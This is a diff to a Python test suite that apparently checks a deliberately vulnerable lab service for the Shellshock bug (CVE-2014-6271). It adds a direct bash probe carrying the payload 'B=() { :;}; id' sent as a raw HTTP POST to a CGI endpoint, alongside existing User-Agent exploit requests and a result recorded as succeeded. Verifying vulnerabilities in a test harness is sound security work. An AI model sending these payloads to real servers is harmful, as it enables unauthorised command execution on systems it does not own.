@@ -112,9 +112,21 @@ class P5VulnerableTests(P5Base):
                        + str(len(dump_body)).encode() + b"\r\n\r\n" + dump_body)
             self.exploit(instance, bounded("P5 UA env dump", ua_dump))
             observed = self.sentinel(instance)
+            # Probe B bypasses httpd entirely: the sh CGI spawns bash with a
+            # crafted environment prefix. If it records uid even while probe
+            # A's value arrives intact, the deficit is the delivery shape of
+            # the exploit UA; if it fails too, the built binary itself does
+            # not carry the import flaw (an honest artifact question).
+            direct_body = (b"env 'B=() { :;}; id' /bin/bash -c id"
+                           b">/scratch/rce-sentinel 2>&1")
+            direct = (b"POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: "
+                      + str(len(direct_body)).encode() + b"\r\n\r\n" + direct_body)
+            self.exploit(instance, bounded("P5 direct bash probe", direct))
+            direct_observed = self.sentinel(instance)
             # Reset the scratch sentinel so the graded uid= offer is unambiguous.
-            rm = b"POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: 27\r\n\r\nrm -f /scratch/rce-sentinel"
-            self.assertEqual(len(rm) - rm.index(b"\r\n\r\n") - 4, 27)
+            rm_body = b"rm -f /scratch/rce-sentinel"
+            rm = (b"POST /cgi-bin/sh HTTP/1.0\r\nUser-Agent: R\r\nContent-Length: "
+                  + str(len(rm_body)).encode() + b"\r\n\r\n" + rm_body)
             self.exploit(instance, bounded("P5 reset", rm))
             self.assertEqual(self.sentinel(instance), b"")
             body = (b"POST /cgi-bin/bash HTTP/1.0\r\nUser-Agent: "
@@ -124,11 +136,13 @@ class P5VulnerableTests(P5Base):
             self.assertTrue(sentinel.startswith(b"uid="),
                             "the injected command never ran inside the service; "
                             f"status {status!r} reply {reply[:160]!r} "
-                            f"sh-observed-UA {observed[:120]!r}")
+                            f"sh-observed-UA {observed[:120]!r} "
+                            f"direct-bash {direct_observed[:120]!r}")
             evidence.append(dict(principal=instance[1].principal,
                                  status=status.decode(),
                                  sentinel_uid=sentinel.decode()[:16],
-                                 sh_observed_ua=observed[:60].decode()))
+                                 sh_observed_ua=observed[:60].decode(),
+                                 direct_bash=direct_observed[:60].decode()))
         self.record("p5_cve_2014_6271_rce",
                     exploit_result="SUCCEEDED", evidence=evidence,
                     note="bash env-import executes the injected command at "
